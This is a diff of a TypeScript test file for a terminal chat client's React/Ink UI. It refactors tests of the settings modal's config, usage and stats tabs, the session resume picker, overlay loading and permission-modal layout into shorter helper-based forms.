-    expect(filteredFrame).not.toContain("Quota polling");
-    expect(filteredFrame).not.toContain("Default effort");
-    expect(filteredFrame).not.toContain("Auto-compact threshold");
-
-    // First Esc clears non-empty search without closing modal
-    await act(async () => {
-      instance.stdin.write("\u001b");
-      await flushEsc();
-    });
-    expect(props.onClose).not.toHaveBeenCalled();
-    const clearedFrame = instance.lastFrame() ?? "";
-    expect(clearedFrame).toContain("Quota polling");
-    expect(clearedFrame).toContain("Session header");
-
-    // '/' focuses search and typing filters too; Backspace trims search
-    await act(async () => {
-      instance.stdin.write("/compact");
-    });
-    expect(instance.lastFrame() ?? "").toContain("Auto-compact threshold");
-    expect(instance.lastFrame() ?? "").not.toContain("Quota polling");
-
-    await act(async () => {
-      instance.stdin.write("\u001b");
-      await flushEsc();
-    });
-    expect(props.onClose).not.toHaveBeenCalled();
-
-    // Second Esc with empty search closes modal
-    await act(async () => {
-      instance.stdin.write("\u001b");
-      await flushEsc();
-    });
-    expect(props.onClose).toHaveBeenCalledTimes(1);
-  });
-
-  it("cycles Default model from the session catalog and shows the mode description", async () => {
-    const props = makeProps({
-      initialTab: "config",
+      localConfig: { ...baseConfig, ...config },
       session: settingsSession({
         availableModes: [
           { id: "default", name: "Default" },
           { id: "accept-edits", name: "Accept Edits", description: "Auto-accept file edits" },
         ],
       }),
-      localConfig: {
-        fileIcons: "unicode",
-        chatDetail: "detailed",
-        defaultMode: "accept-edits",
-        quotaEnabled: true,
-        stickyHeader: true,
-        headerSize: "full",
-      },
-    });
-    let instance!: ReturnType<typeof render>;
-    await act(async () => {
-      instance = render(React.createElement(SettingsModal, props));
-    });
-    const frame = instance.lastFrame() ?? "";
-    expect(frame).toContain("Default model");
-    expect(frame).toContain("agy default");
-    expect(frame).toContain("Auto-accept file edits");
-    await act(async () => {
-      instance.stdin.write("\r");
-    });
-    expect(props.onUpdateConfig).toHaveBeenCalledWith({
-      defaultModel: "gemini-2.5-pro",
-    });
-    await act(async () => {
-      instance.stdin.write("\u001b[B");
-    });
-    await act(async () => {
-      instance.stdin.write("\r");
-    });
-    expect(props.onUpdateConfig).toHaveBeenCalledWith({ defaultMode: "default" });
-  });
-
-  it("toggles Quota polling, cycles Default effort, and toggles Session header on Config tab", async () => {
-    const props = makeProps({
-      initialTab: "config",
-      localConfig: {
-        fileIcons: "unicode",
-        chatDetail: "detailed",
-        defaultMode: "auto",
-        quotaEnabled: true,
-        stickyHeader: true,
-        headerSize: "full",
-        defaultEffort: "low",
-      },
-    });
-
-    let instance!: ReturnType<typeof render>;
-    await act(async () => {
-      instance = render(React.createElement(SettingsModal, props));
-    });
-
-    expect(instance.lastFrame() ?? "").toContain("pinned");
-
-    // 1. Move down past Default model and Default mode, then toggle Quota polling
-    for (let i = 0; i < 2; i += 1) {
-      await act(async () => {
-        instance.stdin.write("\u001b[B");
-      });
-    }
-    await act(async () => {
-      instance.stdin.write("\r");
-    });
-    expect(props.onUpdateConfig).toHaveBeenCalledWith({ quotaEnabled: false });
-
-    // 2. Move down to Default effort and press Enter -> cycles low -> medium
-    await act(async () => {
-      instance.stdin.write("\u001b[B");
-    });
-    await act(async () => {
-      instance.stdin.write("\r");
-    });
-    expect(props.onUpdateConfig).toHaveBeenCalledWith({ defaultEffort: "medium" });
-
-    // 3. Move down to Session header and toggle -> stickyHeader false
-    await act(async () => {
-      instance.stdin.write("\u001b[B");
-    });
-    await act(async () => {
-      instance.stdin.write(" ");
-    });
-    expect(props.onUpdateConfig).toHaveBeenCalledWith({ stickyHeader: false });
-
-    // Rerender with stickyHeader: false shows "scroll with chat"
-    await act(async () => {
-      instance.rerender(
-        React.createElement(SettingsModal, {
-          ...props,
-          localConfig: {
-            quotaEnabled: false,
-            stickyHeader: false,
-            headerSize: "full",
-            fileIcons: "unicode",
-            chatDetail: "detailed",
-            defaultMode: "auto",
-          },
-        }),
-      );
-    });
-    expect(instance.lastFrame() ?? "").toContain("scroll with chat");
-  });
-
-  it("lists Header size (full / small) on Config tab and toggles it via onUpdateConfig", async () => {
-    const onUpdateConfig = vi.fn();
-    const props = makeProps({
-      initialTab: "config",
-      onUpdateConfig,
-      localConfig: {
-        fileIcons: "unicode",
-        chatDetail: "detailed",
-        defaultMode: "auto",
-        quotaEnabled: true,
-        stickyHeader: true,
-        headerSize: "full",
-      },
-    });
-
-    let instance!: ReturnType<typeof render>;
-    await act(async () => {
-      instance = render(React.createElement(SettingsModal, props));
-    });
-
-    const frame = instance.lastFrame() ?? "";
-    expect(frame).toContain("Header size");
-    expect(frame).toContain("full");
-
-    // Filter to "Header size" and press Enter -> toggles to "small"
-    await act(async () => {
-      instance.stdin.write("header size");
-    });
-    await act(async () => {
-      instance.stdin.write("\r");
-    });
-    expect(onUpdateConfig).toHaveBeenCalledWith({ headerSize: "small" });
-
-    // Rerender with headerSize: "small" and press Enter -> toggles to "full"
-    await act(async () => {
-      instance.rerender(
-        React.createElement(SettingsModal, {
-          ...props,
-          localConfig: {
-            ...props.localConfig,
-            headerSize: "small",
-          },
-        }),
-      );
-    });
-    expect(instance.lastFrame() ?? "").toContain("small");
-    await act(async () => {
-      instance.stdin.write("\r");
-    });
-    expect(onUpdateConfig).toHaveBeenCalledWith({ headerSize: "full" });
-  });
-
-  it("edits Auto-compact threshold inline, validates input, rejects invalid values, and clears on empty or 'default'", async () => {
-    const onUpdateConfig = vi.fn();
-    const onClose = vi.fn();
-    const props = makeProps({
-      initialTab: "config",
-      localConfig: {
-        fileIcons: "unicode",
-        chatDetail: "detailed",
-        defaultMode: "auto",
-        quotaEnabled: true,
-        stickyHeader: true,
-        headerSize: "full",
-      },
       onUpdateConfig,
       onClose,
     });
-
-    let instance!: ReturnType<typeof render>;
-    await act(async () => {
-      instance = render(React.createElement(SettingsModal, props));
-    });
-
-    // Move down 8 times to Auto-compact threshold
-    for (let i = 0; i < 8; i += 1) {
-      await act(async () => {
-        instance.stdin.write("\u001b[B");
-      });
-    }
-    // Open inline editor
-    await act(async () => {
-      instance.stdin.write("\r");
-    });
-    expect(instance.lastFrame() ?? "").toContain("Applies on next launch");
-
-    // Invalid value "off" shows inline validation error and does NOT call callback
-    await act(async () => {
-      instance.stdin.write("off");
-    });
-    await act(async () => {
-      instance.stdin.write("\r");
-    });
-    expect(onUpdateConfig).not.toHaveBeenCalled();
-    expect(instance.lastFrame() ?? "").toMatch(/invalid/i);
-
-    // Clear "off" with 3 backspaces, try "150%" -> still invalid
-    await act(async () => {
-      instance.stdin.write("\x7f\x7f\x7f");
-    });
-    await act(async () => {
-      instance.stdin.write("150%");
-    });
-    await act(async () => {
-      instance.stdin.write("\r");
-    });
-    expect(onUpdateConfig).not.toHaveBeenCalled();
-    expect(instance.lastFrame() ?? "").toMatch(/invalid/i);
-
-    // Backspace "150%" (4 chars), enter valid "600K" -> saves "600K" and closes editor
-    await act(async () => {
-      instance.stdin.write("\x7f\x7f\x7f\x7f");
-    });
-    await act(async () => {
-      instance.stdin.write("600K");
-    });
-    await act(async () => {
-      instance.stdin.write("\r");
-    });
-    expect(onUpdateConfig).toHaveBeenCalledWith({ autoCompactOverride: "600K" });
-
-    // Rerender with empty override, open editor and submit "" -> undefined
-    onUpdateConfig.mockClear();
-    await act(async () => {
-      instance.stdin.write("\r");
-    });
-    await act(async () => {
-      instance.stdin.write("\r");
-    });
-    expect(onUpdateConfig).toHaveBeenCalledWith({ autoCompactOverride: undefined });
-
-    // Open editor again and type "default" -> undefined
-    onUpdateConfig.mockClear();
-    await act(async () => {
-      instance.stdin.write("\r");
-    });
-    await act(async () => {
-      instance.stdin.write("default");
-    });
-    await act(async () => {
-      instance.stdin.write("\r");
-    });
-    expect(onUpdateConfig).toHaveBeenCalledWith({ autoCompactOverride: undefined });
-
-    // Open editor and press Esc -> cancels editor without closing modal
-    await act(async () => {
-      instance.stdin.write("\r");
-    });
-    await act(async () => {
-      instance.stdin.write("500K");
-    });
-    // Left/Right arrows do NOT switch tabs while editing Auto-compact threshold
-    await act(async () => {
-      instance.stdin.write("\u001b[C");
-    });
-    expect(instance.lastFrame() ?? "").toContain("Auto-compact threshold:");
-    await act(async () => {
-      instance.stdin.write("\u001b");
-      await flushEsc();
-    });
-    expect(onClose).not.toHaveBeenCalled();
-    expect(onUpdateConfig).toHaveBeenCalledTimes(1); // still from "default" above
+    const view = await mount(React.createElement(SettingsModal, props), [onClose]);
+    await view.run(...steps);
+    expect(onUpdateConfig.mock.calls.map(([patch]) => patch)).toEqual(patches);
+    expect(onClose).toHaveBeenCalledTimes(closes ?? 0);
   });
 
-  it("renders Usage tab with Gemini & Claude/GPT % used, session tokens, auto-compact %, and refreshes on r", async () => {
-    const props = makeProps({
-      initialTab: "usage",
-      localConfig: {
-        fileIcons: "unicode",
-        chatDetail: "detailed",
-        defaultMode: "auto",
-        quotaEnabled: true,
-        stickyHeader: true,
-        headerSize: "full",
-        autoCompactOverride: "600K",
-      },
-      launchAutoCompact: parseAutoCompactOverride("600K"),
-    });
-
-    let instance!: ReturnType<typeof render>;
-    await act(async () => {
-      instance = render(React.createElement(SettingsModal, props));
-    });
-
-    const frame = instance.lastFrame() ?? "";
-    expect(frame).toContain("Gemini Models");
-    expect(frame).toMatch(/█+░+\s+12% used/);
-    expect(frame).toMatch(/█+░+\s+35% used · not started/);
-    expect(frame).toContain("12% used");
-    expect(frame).toContain("4% used");
-    expect(frame).toContain("Claude and GPT models");
-    expect(frame).toContain("35% used");
-    expect(frame).toContain("not started");
-    expect(frame).toContain("2.5k in");
-    expect(frame).toContain("500 out");
-    expect(frame).toContain("50% of auto-compact (600K)");
-
-    await act(async () => {
-      instance.stdin.write("r");
-    });
-    expect(props.onRefreshQuota).toHaveBeenCalledTimes(1);
+  it("notes that a changed auto-compact threshold applies on next launch until the launch value matches", async () => {
+    const props = makeProps({ initialTab: "config", localConfig: { ...baseConfig, autoCompactOverride: "600K" } });
+    const view = await mount(React.createElement(SettingsModal, props));
+    await view.run({ sees: ["Applies on next launch"] });
+    await view.rerender(React.createElement(SettingsModal, { ...props, launchAutoCompact: parseAutoCompactOverride("600K") }));
+    await view.run({ lacks: ["Applies on next launch"] });
   });
 
-  it("renders compact and ultra-compact Usage bucket summaries without the quota ring", async () => {
-    const usageProps = {
+  it("Usage tab shows quota buckets, session tokens and auto-compact %, refreshes on r, and has compact forms", async () => {
+    const usage = {
       initialTab: "usage" as const,
-      localConfig: {
-        fileIcons: "unicode" as const,
-        chatDetail: "detailed" as const, defaultMode: "auto",
-        quotaEnabled: true,
-        stickyHeader: true,
-        headerSize: "full" as const,
-        autoCompactOverride: "600K",
-      },
+      localConfig: { ...baseConfig, autoCompactOverride: "600K" },
       launchAutoCompact: parseAutoCompactOverride("600K"),
     };
-    // Height budgets that select the compact and ultra-compact layouts (formatBucketSummary).
-    const compact = makeProps({ ...usageProps, maxHeightRows: 8 });
-    let instance!: ReturnType<typeof render>;
-    await act(async () => {
-      instance = render(React.createElement(SettingsModal, compact));
-    });
-    const compactFrame = instance.lastFrame() ?? "";
-    expect(compactFrame).toContain("5h: 12% used");
-    expect(compactFrame).not.toMatch(/[○◔◑◕●]/);
-    await act(async () => {
-      instance.unmount();
-    });
-
-    const ultra = makeProps({ ...usageProps, maxHeightRows: 5 });
-    await act(async () => {
-      instance = render(React.createElement(SettingsModal, ultra));
-    });
-    const ultraFrame = instance.lastFrame() ?? "";
-    expect(ultraFrame).toContain("5h 12% used");
-    expect(ultraFrame).not.toMatch(/[○◔◑◕●]/);
-    await act(async () => {
-      instance.unmount();
-    });
-  });
-
-  it("renders Stats tab with heatmap, favorite model, totals, streaks, breakdown, per-model tokens/day, and cycles ranges on t", async () => {
-    const props = makeProps({ initialTab: "stats" });
-
-    let instance!: ReturnType<typeof render>;
-    await act(async () => {
-      instance = render(React.createElement(SettingsModal, props));
-    });
-
-    const allFrame = instance.lastFrame() ?? "";
-    expect(allFrame).toContain("All time");
-    expect(allFrame).toMatch(/[·░▒▓█]/);
-    expect(allFrame).toContain("gemini-2.5-pro");
-    expect(allFrame).toContain("claude-opus-5-5");
-    expect(allFrame).toContain("12k"); // total tokens: 5500 + 1800 + 3100 + 1600 = 12,000
-    expect(allFrame).toContain("Sessions: 3");
-    expect(allFrame).toContain("Active days: 4");
-    expect(allFrame).toContain("3d"); // streak 3d
-    expect(allFrame).toContain("8.2k in");
-    expect(allFrame).toContain("2.7k out");
-    expect(allFrame).toContain("3.5k cached");
-    expect(allFrame).toContain("1.1k thought");
-    expect(allFrame).toMatch(/\/day|\/d/);
-
-    // Press 't' -> 7d (excludes 20-day-old claude turn)
-    await act(async () => {
-      instance.stdin.write("t");
-    });
-    const frame7d = instance.lastFrame() ?? "";
-    expect(frame7d).toContain("7d");
-    expect(frame7d).toContain("6.5k");
-    expect(frame7d).not.toContain("claude-opus-5-5");
-
-    // Press 't' -> 30d (includes 20-day-old claude turn again)
-    await act(async () => {
-      instance.stdin.write("t");
-    });
-    const frame30d = instance.lastFrame() ?? "";
-    expect(frame30d).toContain("30d");
-    expect(frame30d).toContain("claude-opus-5-5");
-
-    // Press 't' -> All time
-    await act(async () => {
-      instance.stdin.write("t");
-    });
-    expect(instance.lastFrame() ?? "").toContain("All time");
-  });
-
-  it("fits cleanly within tight maxHeightRows (16, 10, 6, 4, 2, 1) across all 4 tabs", async () => {
-    const tabs: SettingsTab[] = ["status", "config", "usage", "stats"];
-    for (const tab of tabs) {
-      for (const budget of [16, 10, 6, 4, 2, 1]) {
-        const props = makeProps({
-          initialTab: tab,
-          maxHeightRows: budget,
-          columns: 80,
-        });
-        let inst!: ReturnType<typeof render>;
-        await act(async () => {
-          inst = render(React.createElement(SettingsModal, props));
-        });
-        const frame = inst.lastFrame() ?? "";
-        const lines = frame.split("\n");
-        expect(lines.length).toBeLessThanOrEqual(budget);
-        await act(async () => {
-          inst.unmount();
-        });
-      }
-    }
-  }, 15_000);
-
-  it("renders global status rows and 'no session' for session rows when session is null, and switches tabs cleanly", async () => {
-    const props = makeProps({
-      initialTab: "status",
-      session: null,
-      accountTier: { id: "pro", name: "Google AI Pro" },
-    });
-    let instance!: ReturnType<typeof render>;
-    await act(async () => {
-      instance = render(React.createElement(SettingsModal, props));
-    });
-
-    const statusFrame = instance.lastFrame() ?? "";
-    expect(statusFrame).toContain("v0.1.0");
-    expect(statusFrame).toContain("1.5.25");
-    expect(statusFrame).toContain("Google AI Pro");
-    expect(statusFrame).toContain("/workspace/supergravity");
-    expect(statusFrame).toContain("no session");
-
-    // Switch to Config -> Usage -> Stats via Right Arrow
-    await act(async () => {
-      instance.stdin.write("\u001b[C");
-    });
-    expect(instance.lastFrame() ?? "").toContain("Quota");
-
-    await act(async () => {
-      instance.stdin.write("\u001b[C");
-    });
-    expect(instance.lastFrame() ?? "").toContain("Session tokens");
-
-    await act(async () => {
-      instance.stdin.write("\u001b[C");
-    });
-    expect(instance.lastFrame() ?? "").toContain("All time");
-  });
-
-  it("renders orchestrator controls on Config tab, toggles them, and warns when builder effort is xhigh", async () => {
-    const onUpdateConfig = vi.fn();
-    const props = makeProps({
-      initialTab: "config",
-      onUpdateConfig,
-      localConfig: {
-        fileIcons: "unicode",
-        chatDetail: "detailed",
-        defaultMode: "auto",
-        quotaEnabled: true,
-        stickyHeader: true,
-        headerSize: "full",
-        orchestrator: {
-          enabled: false,
-          planner: {},
-          builder: { effort: "xhigh" },
-          maxParallel: 3,
-          maxConsecutiveBuilderFailures: 2,
-          builderIdleTtlSeconds: 300,
-          maxBuilderTurnsBeforeRecycle: 12,
-          plannerCacheKeepalive: {
-            enabled: false,
-            onlyWhileBuildersActive: true,
-            intervalSeconds: 240,
-            maxPings: 2,
-            minContextTokens: 20_000,
-          },
-        },
+    const props = makeProps(usage);
+    const view = await mount(React.createElement(SettingsModal, props));
+    await view.run(
+      {
+        sees: [
+          "Gemini Models",
+          /█+░+\s+12% used/,
+          /█+░+\s+35% used · not started/,
+          "4% used",
+          "Claude and GPT models",
+          "2.5k in",
+          "500 out",
+          "50% of auto-compact (600K)",
+        ],
       },
-    });
-    let instance!: ReturnType<typeof render>;
-    await act(async () => {
-      instance = render(React.createElement(SettingsModal, props));
-    });
+      "r",
+    );
+    expect(props.onRefreshQuota).toHaveBeenCalledTimes(1);
+    await view.unmount();
 
-    const frame = instance.lastFrame() ?? "";
-    expect(frame).toContain("Orchestrator");
-    expect(frame).toContain("Max parallel builders");
-    expect(frame).toContain("Builder effort");
-    expect(frame).toContain("tier-spread savings");
-    expect(frame).toContain("Planner keepalive");
-
-    // Filter to Orchestrator and press Enter to enable it.
-    await act(async () => {
-      instance.stdin.write("orchestrator");
-    });
-    await act(async () => {
-      instance.stdin.write("\r");
-    });
-    expect(onUpdateConfig).toHaveBeenCalledWith({
-      orchestrator: { enabled: true },
-    });
-  });
-
-  it("advances through searchQuery and searchFocused and closes modal on same-tick double Esc", async () => {
-    const onClose = vi.fn();
-    const props = makeProps({ initialTab: "config", onClose });
-    let instance!: ReturnType<typeof render>;
-    await act(async () => {
-      instance = render(React.createElement(SettingsModal, props));
-    });
-
-    // Focus search via '/' without typing a query, then 1st Esc blurs search without closing.
-    await act(async () => {
-      instance.stdin.write("/");
-    });
-    await act(async () => {
-      instance.stdin.write("\u001b[27u");
-    });
-    expect(onClose).not.toHaveBeenCalled();
-
-    // Focus search again with '/', then two Escs in the same tick: 1st blurs search, 2nd closes modal.
-    await act(async () => {
-      instance.stdin.write("/");
-    });
-    await act(async () => {
-      instance.stdin.write("\u001b[27u\u001b[27u");
-    });
-    expect(onClose).toHaveBeenCalledTimes(1);
-
-    // Now test with a non-empty searchQuery: two Escs in the same tick clear search then close modal.
-    onClose.mockClear();
-    await act(async () => {
-      instance.stdin.write("quota");
-    });
-    expect(instance.lastFrame() ?? "").toContain("quota");
-
-    await act(async () => {
-      instance.stdin.write("\u001b[27u\u001b[27u");
-    });
-    expect(onClose).toHaveBeenCalledTimes(1);
-  });
-
-  it("exits editingAutoCompact and closes modal on same-tick double Esc", async () => {
-    const onClose = vi.fn();
-    const props = makeProps({ initialTab: "config", onClose });
-    let instance!: ReturnType<typeof render>;
-    await act(async () => {
-      instance = render(React.createElement(SettingsModal, props));
-    });
-
-    // Navigate to Auto-compact threshold (index 8) and open inline editor.
-    for (let i = 0; i < 8; i += 1) {
-      await act(async () => {
-        instance.stdin.write("\u001b[B");
-      });
+    // Height budgets that select the compact and ultra-compact bucket summaries (no quota ring).
+    for (const [maxHeightRows, summary] of [
+      [8, "5h: 12% used"],
+      [5, "5h 12% used"],
+    ] as const) {
+      const compact = await mount(React.createElement(SettingsModal, makeProps({ ...usage, maxHeightRows })));
+      await compact.run({ sees: [summary], lacks: [/[○◔◑◕●]/] });
+      await compact.unmount();
     }
-    await act(async () => {
-      instance.stdin.write("\r");
-    });
-    expect(instance.lastFrame() ?? "").toContain("Applies on next launch");
+  });
 
-    // Two Escs in the same tick: 1st exits inline editor, 2nd closes modal.
-    await act(async () => {
-      instance.stdin.write("\u001b[27u\u001b[27u");
-    });
-    expect(onClose).toHaveBeenCalledTimes(1);
+  it("Stats tab: heatmap, models, totals, streak and breakdown; t cycles All time / 7d / 30d", async () => {
+    // Fixed clock just after a DST change: turns sit at local noon, so days never shift.
+    vi.useFakeTimers({ toFake: ["Date"] });
+    vi.setSystemTime(new Date(2026, 2, 10, 12));
+    const view = await mount(React.createElement(SettingsModal, makeProps({ initialTab: "stats" })));
+    await view.run(
+      {
+        // 12k total = 5500 + 1800 + 3100 + 1600; four active days, a 3-day streak.
+        sees: [
+          "All time", /[·░▒▓█]/, "gemini-2.5-pro", "claude-opus-5-5", "12k", "Sessions: 3", "Active days: 4", "3d",
+          "8.2k in", "2.7k out", "3.5k cached", "1.1k thought", /\/day|\/d/,
+        ],
+      },
+      "t",
+      // The 20-day-old claude turn is outside 7d but inside 30d.
+      { sees: ["7d", "6.5k"], lacks: ["claude-opus-5-5"] },
+      "t",
+      { sees: ["30d", "claude-opus-5-5"] },
+      "t",
+      { sees: ["All time"] },
+    );
+  });
 
-    // Re-open with search filter "compact", then 3 Escs in the same tick:
-    // 1st exits inline editor, 2nd clears search, 3rd closes modal.
-    onClose.mockClear();
-    await act(async () => {
-      instance.stdin.write("compact");
-    });
-    // "Header size" also matches "compact"; move to the Auto-compact row.
-    await act(async () => {
-      instance.stdin.write("\u001b[B");
-    });
-    await act(async () => {
-      instance.stdin.write("\r");
-    });
-    expect(instance.lastFrame() ?? "").toContain("Applies on next launch");
-
-    await act(async () => {
-      instance.stdin.write("\u001b[27u\u001b[27u\u001b[27u");
-    });
-    expect(onClose).toHaveBeenCalledTimes(1);
+  it.each(["status", "config", "usage", "stats"] as SettingsTab[])("%s tab fits tight maxHeightRows (16, 10, 6, 4, 2, 1)", async (tab) => {
+    for (const budget of [16, 10, 6, 4, 2, 1]) {
+      const view = await mount(React.createElement(SettingsModal, makeProps({ initialTab: tab, maxHeightRows: budget, columns: 80 })));
+      expect(view.frame().split("\n").length).toBeLessThanOrEqual(budget);
+      await view.unmount();
+    }
   });
 });
 
+function orchestratorConfig(over: Partial<NonNullable<LocalConfig["orchestrator"]>> = {}): NonNullable<LocalConfig["orchestrator"]> {
+  return {
+    enabled: false,
+    planner: {},
+    builder: {},
+    maxParallel: 3,
+    maxConsecutiveBuilderFailures: 2,
+    builderIdleTtlSeconds: 300,
+    maxBuilderTurnsBeforeRecycle: 12,
+    plannerCacheKeepalive: {
+      enabled: false,
+      onlyWhileBuildersActive: true,
+      intervalSeconds: 240,
+      maxPings: 2,
+      minContextTokens: 20_000,
+    },
+    ...over,
+  } as NonNullable<LocalConfig["orchestrator"]>;
+}
+
 describe("<ResumePicker />", () => {
-  afterEach(async () => {
-    await act(async () => {
-      cleanup();
-    });
-  });
+  const pastSessions = [
+    { sessionId: "s-planner", cwd: "/w/app", title: "Planner session" },
+    { sessionId: "s-builder", cwd: "/w/app", title: "Ephemeral builder" },
+    { sessionId: "s-normal", cwd: "/w/app", title: "Normal session" },
+  ];
 
-  it("excludes sessions tagged as builder in localMeta from the resume list", async () => {
-    let instance!: ReturnType<typeof render>;
-    await act(async () => {
-      instance = render(
-        React.createElement(ResumePicker, {
-          pastSessions: [
-            { sessionId: "s-planner", cwd: "/w/app", title: "Planner session" },
-            { sessionId: "s-builder", cwd: "/w/app", title: "Ephemeral builder" },
-            { sessionId: "s-normal", cwd: "/w/app", title: "Normal session" },
-          ],
-          localMeta: {
-            "s-planner": { role: "planner" },
-            "s-builder": { role: "builder", parentSessionId: "s-planner" },
-          },
-          loading: false,
-          rows: 20,
-          columns: 80,
-          onResume: vi.fn(),
-          onClose: vi.fn(),
-        }),
-      );
-    });
-
-    const frame = instance.lastFrame() ?? "";
-    expect(frame).toContain("Planner session");
-    expect(frame).toContain("Normal session");
-    expect(frame).not.toContain("Ephemeral builder");
+  // Builder sessions are never listed; a filter matches titles case-insensitively.
+  it.each([
+    [undefined, ["Planner session", "Normal session"], ["Ephemeral builder"]],
+    ["  NORMAL ", ["Normal session"], ["Planner session", "Ephemeral builder"]],
+    ["builder", [], ["Planner session", "Normal session", "Ephemeral builder"]],
+  ])("filter %j", async (filter, shown, hidden) => {
+    const view = await mount(
+      React.createElement(ResumePicker, {
+        pastSessions,
+        localMeta: {
+          "s-planner": { role: "planner" },
+          "s-builder": { role: "builder", parentSessionId: "s-planner" },
+        },
+        loading: false,
+        rows: 20,
+        columns: 80,
+        filter,
+        onResume: vi.fn(),
+        onClose: vi.fn(),
+      }),
+    );
+    await view.run({ sees: shown, lacks: hidden });
   });
 });
 
 describe("lazy overlay loading", () => {
-  afterEach(async () => {
-    await act(async () => {
-      cleanup();
-    });
-  });
-
   it("opens ModelPicker on the first /model command and closes cleanly on Esc", async () => {
     const { server, store, client } = createConnectedClient();
     await client.start();
@@ -3233,59 +1854,66 @@ describe("lazy overlay loading", () => {
     let instance!: ReturnType<typeof render>;
     try {
       await act(async () => {
-        instance = render(
-          React.createElement(App, {
-            store,
-            client,
-            workspaceRoot: "/workspace/app",
-          }),
-        );
+        instance = render(React.createElement(App, { store, client, workspaceRoot: "/workspace/app" }));
       });
-
       await act(async () => {
         instance.stdin.write("/model");
         instance.stdin.write("\r");
       });
-      await waitForFrame(
-        () => instance.lastFrame() ?? "",
-        (frame) => frame.includes("Select Model"),
-      );
-
+      await waitForFrame(() => instance.lastFrame() ?? "", (frame) => frame.includes("Select Model"));
       await pressEsc(instance.stdin);
-      await waitForFrame(
-        () => instance.lastFrame() ?? "",
-        (frame) => !frame.includes("Select Model"),
-      );
+      await waitForFrame(() => instance.lastFrame() ?? "", (frame) => !frame.includes("Select Model"));
     } finally {
       await client.stop();
     }
-
     expect(server.invariantErrors).toEqual([]);
   });
 
   it("closes immediately on Esc while a lazy overlay chunk is still suspended", async () => {
     const onClose = vi.fn();
-    const NeverResolvingOverlay = React.lazy(
-      () => new Promise<{ default: React.ComponentType }>(() => {}),
+    const NeverResolvingOverlay = React.lazy(() => new Promise<{ default: React.ComponentType }>(() => {}));
+    const view = await mount(
+      <React.Suspense fallback={<SuspenseEscFallback onClose={onClose} />}>
+        <NeverResolvingOverlay />
+      </React.Suspense>,
     );
-
-    let instance!: ReturnType<typeof render>;
-    await act(async () => {
-      instance = render(
-        <React.Suspense fallback={<SuspenseEscFallback onClose={onClose} />}>
-          <NeverResolvingOverlay />
-        </React.Suspense>,
-      );
-    });
-
-    expect(instance.lastFrame() ?? "").toBe("");
-    await act(async () => {
-      instance.stdin.write("\u001b");
-      await flushEsc();
-    });
+    expect(view.frame()).toBe("");
+    await view.run(ESC);
     expect(onClose).toHaveBeenCalledTimes(1);
-    expect(OverlayHost).toBeDefined();
   });
+});
+
+
+describe("PermissionModal narrow width", () => {
+  it("counts every wrapped title row the modal renders", async () => {
+    for (const width of [40, 50]) {
+      for (let length = width - 8; length <= width + 4; length += 1) {
+        const title = "word ".repeat(length).slice(0, length).trimEnd();
+        const permission = makePermission({ title, rawInput: undefined });
+        let instance!: ReturnType<typeof render>;
+        await act(async () => {
+          instance = render(
+            React.createElement(
+              Box,
+              { width, flexDirection: "column" },
+              React.createElement(PermissionModal, {
+                permission,
+                onSelect: vi.fn(),
+                onCancel: vi.fn(),
+                columns: width,
+              }),
+            ),
+          );
+        });
+        expect((instance.lastFrame() ?? "").split("\n").length, `${width}x${length}`).toBe(
+          permissionModalRows(permission, 0, 3, width),
+        );
+        await act(async () => {
+          cleanup();
+        });
+      }
+    }
+  }, 30_000);
 });
 
 describe("SettingsModal tabs, colors and motion", () => {
@@ -3401,15 +2029,6 @@ describe("SettingsModal tabs, colors and motion", () => {
     expect(lines.filter((l) => l.includes("Esc")).length).toBe(1);
   });
 });
-
-const realPerformanceNow = performance.now.bind(performance);
-let enterGuardOffset = 0;
-
-/** Moves the modal's clock past its Enter guard instead of sleeping through it. */
-function pastEnterGuard(): void {
-  enterGuardOffset += PERMISSION_ENTER_GUARD_MS;
-  vi.spyOn(performance, "now").mockImplementation(() => realPerformanceNow() + enterGuardOffset);
-}
 
 describe("keys coalesced into one stdin chunk", () => {
   afterEach(async () => {
@@ -3614,6 +2233,7 @@ describe("permission modal decisions", () => {
     });
     expect(onSelect).toHaveBeenCalledWith("once", expect.anything());
   });
+
   it.each([
     [[["aa", "allow_always"], ["ra", "reject_always"]], "ra"],
     [[["ro", "reject_once"]], "ro"],
@@ -3821,7 +2441,7 @@ describe("ask_question layout and layered Esc", () => {
 });
 
 describe("help overlay", () => {
-  const renderHelp = (onClose = vi.fn()) =>
+    const renderHelp = (onClose = vi.fn()) =>
     renderTty(
       React.createElement(HelpOverlay, {
         availableCommands: [{ name: "compact", description: "Compact context" }],
@@ -4142,7 +2762,8 @@ describe("SettingsModal Config tab keys in one chunk", () => {
 
 describe("reduced motion row", () => {
   const catalog = { models: [], modes: [] };
-  const motionRow = (env: NodeJS.ProcessEnv, reducedMotion?: boolean) =>
+
+    const motionRow = (env: NodeJS.ProcessEnv, reducedMotion?: boolean) =>
     buildConfigRows({ reducedMotion } as never, null, catalog, env).find((r) => r.id === "motion");
 
   it("shows the effective value when the environment forces reduced motion", () => {
@@ -4185,6 +2806,7 @@ describe("permission modal in short terminals", () => {
       { optionId: "c", name: "Reject", kind: "reject_once" },
     ],
   };
+
   const budgetFor = (rows: number, permission: PendingPermission, detailLineCount: number) =>
     useLayoutBudget({
       rows,
@@ -4208,7 +2830,7 @@ describe("permission modal in short terminals", () => {
         25,
         budget.permissionDetailRows,
         80,
-        budget.permissionShowToolName,
+        budget.permissionForm,
       );
       expect(budget.headerRows + modal + PROMPT_ROWS + FOOTER_ROWS, `rows ${rows}`).toBeLessThanOrEqual(rows);
     }
